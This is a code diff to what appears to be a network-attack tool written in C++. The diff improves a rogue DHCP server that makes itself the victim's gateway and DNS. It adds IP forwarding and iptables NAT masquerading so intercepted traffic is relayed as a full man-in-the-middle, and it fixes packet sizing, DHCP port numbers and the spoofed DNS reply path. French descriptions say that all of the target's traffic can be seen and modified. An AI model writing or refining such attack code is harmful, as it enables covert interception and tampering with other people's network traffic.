@@ -87,8 +87,13 @@ public:
 
         run_ip_command("ip addr replace " + std::string(kRogueGateway) +
                        "/24 dev " + context.interface_name());
+        // Forward and NAT the target's traffic so this is a real MITM and not
+        // a blackhole (works when an uplink exists, i.e. switch mode).
+        run_ip_command("sysctl -w net.ipv4.ip_forward=1");
+        run_ip_command("iptables -t nat -A POSTROUTING -o " + context.interface_name() +
+                       " -j MASQUERADE");
         context.log(std::string("rogue dhcp up: gw/dns ") + kRogueGateway + " mac " +
-                    mac_to_string(our_mac));
+                    mac_to_string(our_mac) + " (forwarding+nat)");
 
         std::thread dns_thread([this, &context, our_mac]() { dns_loop(context, our_mac); });
 
@@ -238,7 +243,8 @@ private:
         reply.options = std::move(options);
 
         std::vector<uint8_t> packet = frames::build_dhcp(reply);
-        std::vector<uint8_t> frame(14 + packet.size());
+        // Ethernet(14) + IPv4(20) + UDP(8) + BOOTP/DHCP payload.
+        std::vector<uint8_t> frame(14 + 20 + 8 + packet.size());
         const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
         build_ethernet_header(frame.data(), broadcast, our_mac, ETH_P_IP);
         // IPv4 + UDP headers.
@@ -291,7 +297,11 @@ private:
             if (ready <= 0) {
                 continue;
             }
-            const ssize_t length = ::recv(fd, buffer.data(), buffer.size(), 0);
+            sockaddr_in sender{};
+            socklen_t sender_length = sizeof(sender);
+            const ssize_t length = ::recvfrom(fd, buffer.data(), buffer.size(), 0,
+                                              reinterpret_cast<sockaddr*>(&sender),
+                                              &sender_length);
             if (length < 16) {
                 continue;
             }
@@ -312,10 +322,6 @@ private:
                             reinterpret_cast<const uint8_t*>(&answer_ip),
                             reinterpret_cast<const uint8_t*>(&answer_ip) + 4);
 
-            sockaddr_in sender{};
-            socklen_t sender_length = sizeof(sender);
-            ::recvfrom(fd, buffer.data(), buffer.size(), MSG_PEEK,
-                       reinterpret_cast<sockaddr*>(&sender), &sender_length);
             ::sendto(fd, response.data(), response.size(), 0,
                      reinterpret_cast<sockaddr*>(&sender), sender_length);
 
@@ -501,7 +507,8 @@ private:
                                     const uint8_t our_mac[6],
                                     const frames::DhcpMessage& message) {
         std::vector<uint8_t> packet = frames::build_dhcp(message);
-        std::vector<uint8_t> frame(14 + packet.size());
+        // Ethernet(14) + IPv4(20) + UDP(8) + BOOTP/DHCP payload.
+        std::vector<uint8_t> frame(14 + 20 + 8 + packet.size());
         const uint8_t broadcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
         build_ethernet_header(frame.data(), broadcast, our_mac, ETH_P_IP);
         uint8_t* ipv4_header = frame.data() + 14;
@@ -519,7 +526,7 @@ private:
         ipv4_header[10] = static_cast<uint8_t>(checksum >> 8);
         ipv4_header[11] = static_cast<uint8_t>(checksum & 0xFF);
         uint8_t* udp_header = ipv4_header + 20;
-        udp_header[0] = 0x43; udp_header[1] = 0x44; // 67 -> 68
+        udp_header[0] = 0x44; udp_header[1] = 0x43; // client 68 -> server 67
         const uint16_t udp_length = static_cast<uint16_t>(8 + packet.size());
         udp_header[4] = static_cast<uint8_t>(udp_length >> 8);
         udp_header[5] = static_cast<uint8_t>(udp_length & 0xFF);
@@ -701,8 +708,10 @@ const AttackInfo& rogue_dhcp_info() {
         "On devient la passerelle et le DNS de la cible.",
         "Tout le trafic Internet de la cible traverse notre carte: on peut tout voir et tout modifier (MITM complet).",
         "Quand la cible demande une adresse IP, on repond en lui donnant NOTRE passerelle et NOTRE DNS. "
-        "Elle navigue donc via nous sans s'en apercevoir. C'est l'attaque par defaut: elle marche sur "
-        "n'importe quel port switch non protege et en branchement direct.",
+        "Elle navigue donc via nous sans s'en apercevoir. En mode switch, nous forwardons et "
+        "NATons son trafic (vrai MITM); en branchement direct sans uplink, son Internet "
+        "passe par nous mais ne sort pas (blackhole). Attaque par defaut: marche sur "
+        "n'importe quel port switch non protege.",
         "", AttackCategory::Infra,
         "port switch non protege ou cable direct; la cible doit prendre un bail DHCP", true);
     return info;
